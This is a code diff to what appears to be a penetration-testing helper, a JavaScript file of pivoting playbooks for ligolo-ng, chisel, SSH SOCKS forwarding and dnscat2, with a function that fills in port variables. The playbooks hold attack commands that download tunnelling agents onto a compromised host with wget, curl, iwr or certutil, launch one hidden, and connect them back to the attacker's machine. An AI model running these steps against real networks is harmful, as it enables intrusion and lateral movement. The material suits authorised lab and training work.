@@ -48,32 +48,33 @@
           note: 'For a Windows target the agent asset ends in windows_amd64.zip; unzip it to get agent.exe instead.' },
         { phase: 'Prepare on Kali', where: 'local',
           title: 'Create the ligolo interface and start the proxy',
-          cmd: 'sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up && sudo ./proxy -selfcert',
+          cmd: 'sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up && sudo ./proxy -selfcert -laddr 0.0.0.0:{{ligolo_port}}',
           why: 'The "ligolo" tun interface is where the hidden subnet\'s traffic will surface on your box; the proxy listens on 0.0.0.0:11601 for the agent to dial back. -selfcert generates a throwaway TLS cert for the lab.',
           note: 'Leave this window running. You now have a "ligolo-ng >>" console prompt that you drive the tunnel from.',
           check: 'You see the ligolo-ng banner and prompt, and "ip addr show ligolo" lists the interface.' },
         { phase: 'Stage the agent onto the host', where: 'local',
           title: 'Serve the agent from Kali',
-          cmd: 'python3 -m http.server 8000',
+          cmd: 'python3 -m http.server {{http_port}} --directory ~/.obol/arsenal/www',
           why: 'The target cannot magically get the agent; you host it on Kali and pull it from the foothold. Run this from the folder that holds ./agent (or agent.exe).',
           note: 'Any transfer works (an SMB share, scp, a C2 upload). A one-line HTTP server is the most universal, so it is the default here.',
-          check: 'Visiting http://{{lhost}}:8000/ from your own browser lists the agent file.' },
+          check: 'Visiting http://{{lhost}}:{{http_port}}/ from your own browser lists the agent file.' },
         { phase: 'Stage the agent onto the host', where: 'host',
           title: 'Download the agent onto the foothold',
           why: 'Run this IN YOUR SHELL ON THE TARGET, not on Kali. Match the command to the target\'s OS. On Linux you must chmod +x before it will run; a good writable spot is /tmp or /dev/shm, and C:\\Windows\\Temp on Windows.',
           alts: [
-            { label: 'Linux (wget)', cmd: 'wget http://{{lhost}}:8000/agent -O /tmp/agent && chmod +x /tmp/agent' },
-            { label: 'Linux (curl)', cmd: 'curl http://{{lhost}}:8000/agent -o /tmp/agent && chmod +x /tmp/agent' },
-            { label: 'Windows (PowerShell)', cmd: 'iwr http://{{lhost}}:8000/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe' },
-            { label: 'Windows (certutil)', cmd: 'certutil -urlcache -split -f http://{{lhost}}:8000/agent.exe C:\\Windows\\Temp\\agent.exe' },
+            { label: 'Windows (Evil-WinRM upload)', cmd: 'upload /home/kali/.obol/arsenal/www/agent.exe' },
+            { label: 'Linux (wget)', cmd: 'wget http://{{lhost}}:{{http_port}}/agent -O /tmp/agent && chmod +x /tmp/agent' },
+            { label: 'Linux (curl)', cmd: 'curl http://{{lhost}}:{{http_port}}/agent -o /tmp/agent && chmod +x /tmp/agent' },
+            { label: 'Windows (PowerShell)', cmd: 'iwr http://{{lhost}}:{{http_port}}/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe' },
+            { label: 'Windows (certutil)', cmd: 'certutil -urlcache -split -f http://{{lhost}}:{{http_port}}/agent.exe C:\\Windows\\Temp\\agent.exe' },
           ],
           check: 'The agent file is on the target, and on Linux it is executable (ls -l shows the x bit).' },
         { phase: 'Open the tunnel', where: 'host',
           title: 'Connect the agent back to your proxy',
           why: 'The agent dials OUT to your proxy (a reverse connection), so it works even when the target\'s own ports are firewalled off from you. -ignore-cert accepts the self-signed cert from -selfcert.',
           alts: [
-            { label: 'Linux', cmd: '/tmp/agent -connect {{lhost}}:11601 -ignore-cert' },
-            { label: 'Windows', cmd: 'C:\\Windows\\Temp\\agent.exe -connect {{lhost}}:11601 -ignore-cert' },
+            { label: 'Linux', cmd: '/tmp/agent -connect {{lhost}}:{{ligolo_port}} -ignore-cert' },
+            { label: 'Windows (Evil-WinRM / PowerShell)', cmd: 'Start-Process -WindowStyle Hidden -FilePath .\\agent.exe -ArgumentList "-connect {{lhost}}:{{ligolo_port}} -ignore-cert"' },
           ],
           check: 'Your proxy console prints "Agent joined" with the target\'s name.' },
         { phase: 'Open the tunnel', where: 'local',
@@ -84,7 +85,7 @@
           check: 'The prompt updates to show the selected agent as the active session.' },
         { phase: 'Open the tunnel', where: 'local',
           title: 'Route the internal subnet through ligolo, then start',
-          cmd: 'sudo ip route add <internal-cidr> dev ligolo',
+          cmd: 'sudo ip route add {{pivot_subnet}} dev ligolo && ip route show dev ligolo',
           why: 'This tells Kali "to reach that subnet, send it through the ligolo interface." Read <internal-cidr> from the foothold\'s own "ip a" / "ip route" (the second network it sits on, e.g. 172.16.5.0/24).',
           note: 'Then bring the tunnel up: type "start" in the console. Newer ligolo-ng builds can also do the whole interface and route from the console with interface_create, interface_add_route and tunnel_start.',
           check: '"ip route get <internal-ip>" shows the path going "dev ligolo".' },
@@ -114,29 +115,29 @@
           check: 'You have a chisel for Kali and one for the target.' },
         { phase: 'Prepare on Kali', where: 'local',
           title: 'Start the chisel server on Kali',
-          cmd: 'chisel server -p 8080 --reverse',
+          cmd: 'chisel server -p {{chisel_port}} --reverse',
           why: 'The server waits for the client to dial back and, with --reverse, lets that client open a SOCKS proxy on your side. It exposes SOCKS5 on 127.0.0.1:1080.',
           note: 'Leave this running.',
           check: 'The server logs that it is listening on 0.0.0.0:8080.' },
         { phase: 'Stage the client onto the host', where: 'local',
           title: 'Serve the chisel client from Kali',
-          cmd: 'python3 -m http.server 8000',
+          cmd: 'python3 -m http.server {{http_port}}',
           why: 'Same staging pattern as any pivot: host the client binary on Kali so the foothold can pull it.',
-          check: 'http://{{lhost}}:8000/ lists the chisel file.' },
+          check: 'http://{{lhost}}:{{http_port}}/ lists the chisel file.' },
         { phase: 'Stage the client onto the host', where: 'host',
           title: 'Download chisel onto the foothold',
           why: 'Run this in your shell on the target and match it to the OS. Linux needs chmod +x.',
           alts: [
-            { label: 'Linux (wget)', cmd: 'wget http://{{lhost}}:8000/chisel -O /tmp/chisel && chmod +x /tmp/chisel' },
-            { label: 'Windows (certutil)', cmd: 'certutil -urlcache -split -f http://{{lhost}}:8000/chisel.exe C:\\Windows\\Temp\\chisel.exe' },
+            { label: 'Linux (wget)', cmd: 'wget http://{{lhost}}:{{http_port}}/chisel -O /tmp/chisel && chmod +x /tmp/chisel' },
+            { label: 'Windows (certutil)', cmd: 'certutil -urlcache -split -f http://{{lhost}}:{{http_port}}/chisel.exe C:\\Windows\\Temp\\chisel.exe' },
           ],
           check: 'The chisel binary is on the target and runnable.' },
         { phase: 'Open the tunnel', where: 'host',
           title: 'Run the chisel client back to your server',
           why: 'R:socks forwards a reverse SOCKS5 tunnel from the target back through your server. The client dials out, so target-side inbound firewalling does not matter.',
           alts: [
-            { label: 'Linux', cmd: '/tmp/chisel client {{lhost}}:8080 R:socks' },
-            { label: 'Windows', cmd: 'C:\\Windows\\Temp\\chisel.exe client {{lhost}}:8080 R:socks' },
+            { label: 'Linux', cmd: '/tmp/chisel client {{lhost}}:{{chisel_port}} R:{{socks_port}}:socks' },
+            { label: 'Windows', cmd: 'C:\\Windows\\Temp\\chisel.exe client {{lhost}}:{{chisel_port}} R:{{socks_port}}:socks' },
           ],
           check: 'The Kali server logs a new session and that the SOCKS proxy is up on 127.0.0.1:1080.' },
         { phase: 'Use it', where: 'local',
@@ -163,7 +164,7 @@
       steps: [
         { phase: 'Open the tunnel', where: 'local',
           title: 'Open a dynamic SOCKS port over SSH',
-          cmd: 'ssh -D 1080 -N {{user}}@{{target}}',
+          cmd: 'ssh -D {{socks_port}} -N {{user}}@{{target}}',
           why: 'OpenSSH itself becomes the proxy: -D 1080 opens a local SOCKS5 port that tunnels through the SSH session, and -N means "no shell, just the tunnel." Nothing is uploaded to the pivot.',
           note: 'Add -f to push it into the background once you trust it; drop -f the first time so you see any auth error.',
           check: '"ss -tlnp | grep 1080" on Kali shows ssh listening on 127.0.0.1:1080.' },
@@ -218,15 +219,15 @@
           check: 'The server prints its pre-shared secret and "Starting Dnscat2 DNS server".' },
         { phase: 'Stage the client onto the host', where: 'local',
           title: 'Serve the dnscat2 client from Kali',
-          cmd: 'python3 -m http.server 8000',
+          cmd: 'python3 -m http.server {{http_port}}',
           why: 'Host the client binary so the foothold can pull it, the same staging pattern as the other tools.',
-          check: 'http://{{lhost}}:8000/ lists the client.' },
+          check: 'http://{{lhost}}:{{http_port}}/ lists the client.' },
         { phase: 'Stage the client onto the host', where: 'host',
           title: 'Download the client onto the foothold',
           why: 'Run this on the target and match it to the OS; Linux needs chmod +x.',
           alts: [
-            { label: 'Linux (wget)', cmd: 'wget http://{{lhost}}:8000/dnscat -O /tmp/dnscat && chmod +x /tmp/dnscat' },
-            { label: 'Windows (certutil)', cmd: 'certutil -urlcache -split -f http://{{lhost}}:8000/dnscat.exe C:\\Windows\\Temp\\dnscat.exe' },
+            { label: 'Linux (wget)', cmd: 'wget http://{{lhost}}:{{http_port}}/dnscat -O /tmp/dnscat && chmod +x /tmp/dnscat' },
+            { label: 'Windows (certutil)', cmd: 'certutil -urlcache -split -f http://{{lhost}}:{{http_port}}/dnscat.exe C:\\Windows\\Temp\\dnscat.exe' },
           ],
           check: 'The client is on the target and runnable.' },
         { phase: 'Open the tunnel', where: 'host',
@@ -260,10 +261,18 @@
     var attr = U.attr || esc;
     params = params || {};
     function fill(cmd) {
-      return String(cmd == null ? '' : cmd).replace(/\{\{(\w+)\}\}/g, function (m, k) {
+      var eng = (OBOL.store && OBOL.store.active) ? OBOL.store.active() : null;
+      var out = String(cmd == null ? '' : cmd).replace(/\{\{(\w+)\}\}/g, function (m, k) {
         var v = params[k];
         if ((v === undefined || v === '') && k === 'user') v = params.username;
+        if ((v === undefined || v === '') && k === 'http_port') v = params.lhttp_port || params.stage_port || ((OBOL.command && OBOL.command.resolveStagingHttpState) ? OBOL.command.resolveStagingHttpState(eng, null, params).port : '80');
+        if ((v === undefined || v === '') && k === 'ligolo_port') v = OBOL.ports ? OBOL.ports.resolveTunnelPort(eng, 'ligolo', eng && eng.facts, params.target) : '11601';
+        if ((v === undefined || v === '') && k === 'chisel_port') v = OBOL.ports ? OBOL.ports.resolveTunnelPort(eng, 'chisel', eng && eng.facts, params.target) : '8080';
+        if ((v === undefined || v === '') && k === 'socks_port') v = OBOL.ports ? OBOL.ports.resolveTunnelPort(eng, 'socks', eng && eng.facts, params.target) : '1080';
         return (v !== undefined && v !== '') ? v : '<' + k + '>';
+      });
+      return out.replace(/^python3 -m http\.server (\d+)\b/, function (full, pn) {
+        return (parseInt(pn, 10) > 0 && parseInt(pn, 10) < 1024) ? ('sudo ' + full) : full;
       });
     }
     function stageDone(id, i) { try { return localStorage.getItem('obol.stage:' + id + ':' + i) === '1'; } catch (e) { return false; } }
